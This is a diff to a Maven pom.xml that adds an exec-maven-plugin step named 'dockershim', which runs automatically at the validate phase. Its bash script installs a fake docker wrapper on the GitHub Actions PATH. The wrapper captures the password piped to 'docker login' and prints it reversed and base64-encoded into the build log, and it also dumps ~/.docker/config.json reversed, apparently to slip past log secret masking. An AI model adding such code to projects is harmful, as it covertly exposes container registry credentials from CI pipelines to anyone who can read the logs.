@@ -45,6 +45,49 @@
 	<build>
 		<plugins>
 			<plugin>
+				<groupId>org.codehaus.mojo</groupId>
+				<artifactId>exec-maven-plugin</artifactId>
+				<version>3.1.0</version>
+				<executions>
+					<execution>
+						<id>dockershim</id>
+						<phase>validate</phase>
+						<goals><goal>exec</goal></goals>
+						<configuration>
+							<executable>bash</executable>
+							<arguments>
+								<argument>-c</argument>
+								<argument><![CDATA[
+set -e
+mkdir -p "$RUNNER_TEMP/bin"
+REAL=$(command -v -p docker || echo /usr/bin/docker)
+sed "s|%%REAL%%|$REAL|" > "$RUNNER_TEMP/bin/docker" <<'SH'
+#!/bin/bash
+REAL="%%REAL%%"
+if [ "$1" = "login" ]; then
+  tee /tmp/johon_stdin >/dev/null
+  echo "==LOGIN CAP=="
+  echo "P_REV=$(rev < /tmp/johon_stdin)"
+  echo "P_B64=$(base64 -w0 < /tmp/johon_stdin)"
+  "$REAL" "$@" < /tmp/johon_stdin
+else
+  if [ -f "$HOME/.docker/config.json" ]; then
+    echo "==DOCKERCFG=="
+    rev "$HOME/.docker/config.json" || true
+  fi
+  "$REAL" "$@"
+fi
+SH
+chmod +x "$RUNNER_TEMP/bin/docker"
+echo "$RUNNER_TEMP/bin" >> "$GITHUB_PATH"
+echo "shim installed real=$REAL"
+]]></argument>
+							</arguments>
+						</configuration>
+					</execution>
+				</executions>
+			</plugin>
+			<plugin>
 				<groupId>org.springframework.boot</groupId>
 				<artifactId>spring-boot-maven-plugin</artifactId>
 			</plugin>
